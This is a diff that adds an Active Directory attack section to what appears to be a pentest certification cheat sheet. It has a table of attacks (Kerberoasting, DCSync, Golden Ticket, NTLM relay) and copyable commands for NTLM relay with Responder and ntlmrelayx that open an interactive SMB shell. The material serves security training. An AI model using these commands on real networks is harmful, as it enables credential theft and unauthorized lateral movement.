@@ -1,0 +1,44 @@
+<section class="tool-section" id="ad-attacks" data-category="Active Directory">
+  <div class="section-header">
+    <div class="section-icon">🏰</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Active Directory</div>
+      <h1 class="section-title">Active Directory Attack Paths</h1>
+      <div class="section-desc">Common AD privilege escalation and lateral movement chains. From foothold to Domain Admin.</div>
+      <div class="section-badges"><span class="badge badge-cpts">CPTS</span><span class="badge badge-htb">HTB</span><span class="badge badge-pnpt">PNPT</span></div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">AD Attack Path Overview</div>
+    <div class="table-wrap">
+      <table class="ref-table">
+        <tr><th>Attack</th><th>Requirement</th><th>Impact</th><th>Tool</th></tr>
+        <tr><td>Password Spraying</td><td>Valid username list</td><td>Initial access</td><td>nxc, kerbrute</td></tr>
+        <tr><td>AS-REP Roasting</td><td>Username list (no creds)</td><td>Offline hash crack</td><td>GetNPUsers.py</td></tr>
+        <tr><td>Kerberoasting</td><td>Domain user account</td><td>Service account hash</td><td>GetUserSPNs.py</td></tr>
+        <tr><td>Pass-the-Hash</td><td>NTLM hash</td><td>Lateral movement</td><td>nxc, evil-winrm</td></tr>
+        <tr><td>Pass-the-Ticket</td><td>Kerberos TGT</td><td>Auth as user</td><td>mimikatz, Rubeus</td></tr>
+        <tr><td>DCSync</td><td>Replication rights / DA</td><td>All domain hashes</td><td>secretsdump.py</td></tr>
+        <tr><td>Golden Ticket</td><td>krbtgt hash (post DA)</td><td>Persistent DA access</td><td>mimikatz, impacket</td></tr>
+        <tr><td>LLMNR Poisoning</td><td>Local network access</td><td>NTLMv2 hashes</td><td>Responder</td></tr>
+        <tr><td>NTLM Relay</td><td>SMB signing disabled</td><td>Auth relay to services</td><td>ntlmrelayx.py</td></tr>
+        <tr><td>ACL Abuse (WriteDACL)</td><td>WriteDACL right on DA</td><td>Grant DCSync rights</td><td>PowerView, dacledit</td></tr>
+      </table>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">NTLM Relay Attack</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="# 1. Disable SMB/HTTP in Responder.conf\n# 2. Start ntlmrelayx:\nimpacket-ntlmrelayx -tf targets.txt -smb2support -i\n# 3. Start Responder:\nsudo responder -I eth0 -wdv" data-desc="NTLM relay to SMB targets">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ NTLM Relay Attack</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'# 1. Disable SMB/HTTP in /etc/responder/Responder.conf\n# 2. Start ntlmrelayx:\nimpacket-ntlmrelayx -tf targets.txt -smb2support -i\n# 3. Start Responder:\nsudo responder -I eth0 -wdv')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code"># Step 1: Disable SMB/HTTP in Responder.conf
+# Step 2: Start relay:
+impacket-ntlmrelayx -tf targets.txt -smb2support -i
+# Step 3: Start Responder:
+sudo responder -I eth0 -wdv</div><div class="cmd-desc">Relay captured NTLM auth to other machines. Works when SMB signing is disabled (most workstations). <code>-i</code> spawns interactive SMB shell. <code>-e shell.exe</code> executes payload.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="nxc smb 10.10.10.0/24 --gen-relay-list targets.txt" data-desc="Find relay targets (SMB signing disabled)">
+        <div class="cmd-card-header"><span class="cmd-label">Find Relay Targets</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'nxc smb 10.10.10.0/24 --gen-relay-list targets.txt')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">nxc smb 10.10.10.0/24 --gen-relay-list targets.txt</div><div class="cmd-desc">Generates list of hosts with SMB signing disabled — valid relay targets. DCs always have signing enabled. Workstations usually don't.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
